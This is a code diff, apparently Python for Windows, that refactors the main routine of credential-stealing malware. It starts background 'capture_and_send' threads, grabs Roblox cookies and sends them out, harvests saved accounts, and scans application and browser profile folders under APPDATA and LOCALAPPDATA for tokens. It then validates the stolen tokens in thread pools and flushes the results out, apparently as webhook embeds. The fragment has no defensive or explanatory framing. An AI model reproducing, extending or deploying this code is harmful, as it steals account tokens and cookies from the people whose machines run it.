+        threading.Thread(target=capture_and_send, daemon=True).start()
+        threading.Thread(target=_flusher, daemon=True).start()
 
-        pool = ThreadPoolExecutor(max_workers=MAX_WORKERS)
+        VALIDATE = ThreadPoolExecutor(max_workers=MAX_WORKERS)
+        AUX = ThreadPoolExecutor(max_workers=AUX_WORKERS)
+
         try:
-            seen_cand.clear()
-            for tok, plat in sp_pending():
-                seen_cand.add((tok.encode(), plat.encode()))
-                pool.submit(safe_process_token, tok, plat)
+            # ---- resume queue first, so network work overlaps the scan
+            pend = sp_pending()
+            for tok, plat in pend:
+                tb, pb = tok.encode(), plat.encode()
+                with seen_lock:
+                    seen_cand.add((tb, pb))
+                VALIDATE.submit(safe_process_token, tok, plat)
+            log("spool resumed: %d" % len(pend))
 
             L = os.environ.get("LOCALAPPDATA")
             R = os.environ.get("APPDATA")
 
-            if L and R and not late():
+            if L and R:
                 cookies = grab_roblox()
                 if cookies:
                     log("roblox cookies: %d" % len(cookies))
                     send_roblox(cookies)
 
-                all_tokens = bytearray()
-                grab_saved_accounts(all_tokens)
-
-                for name, sub in APP_TARGETS:
-                    if late():
-                        break
-                    path = R + sub
-                    if os.path.isdir(path):
-                        scan_tokens(path, name, False, all_tokens)
-
-                for name, sub in FLAT_BROWSERS:
-                    if late():
-                        break
-                    path = R + sub
-                    if os.path.isdir(path):
-                        scan_tokens(path, name, True, all_tokens)
-
-                for name, sub, browser in PROFILE_ROOTS:
-                    if late():
-                        break
-                    root = L + sub
-                    if os.path.isdir(root):
-                        enum_profiles(root, name, browser, all_tokens)
-
-                if not late():
-                    enum_firefox(R, all_tokens)
-
-                for line in bytes(all_tokens).split(b"\n"):
+                creds = bytearray()
+                grab_saved_accounts(creds)
+                pairs = []
+                for line in bytes(creds).split(b"\n"):
                     if not line:
                         continue
                     us = line.find(b"\x1f")
-                    tok = line[:us] if us >= 0 else line
-                    plat = line[us + 1:] if us >= 0 else b"?"
-                    if not (30 <= len(tok) < 200 and len(plat) < 64):
+                    if us < 0:
                         continue
-                    key = (tok, plat)
-                    if key in seen_cand:
-                        continue
-                    seen_cand.add(key)
-                    ts = tok.decode("utf-8", "replace")
-                    ps = plat.decode("utf-8", "replace")
-                    sp_add(ts, ps)
-                    pool.submit(safe_process_token, ts, ps)
-        finally:
-            pool.shutdown(wait=True)
+                    pairs.append((line[:us], line[us + 1:]))
+                submit_pairs(pairs)
 
-        cam.join(15)
-        sp_compact()
-        log("done")
-        return 0
+                jobs = build_jobs(L, R)
+                log("scan jobs: %d" % len(jobs))
+                total = 0
+                for res in scan_all(jobs):
+                    total += submit_pairs(res)
+                log("new candidates: %d" % total)
+
+            VALIDATE.shutdown(wait=True)
+            AUX.shutdown(wait=True)
+            _eb_stop.set()
+            flush_embeds()
+            sp_compact()
+            log("done")
+            return 0
+        finally:
+            _eb_stop.set()
+            try:
+                VALIDATE.shutdown(wait=False)
+            except Exception:
+                pass
+            try:
+                AUX.shutdown(wait=False)
+            except Exception:
+                pass
     finally:
         if mtx:
             kernel32.CloseHandle(mtx)
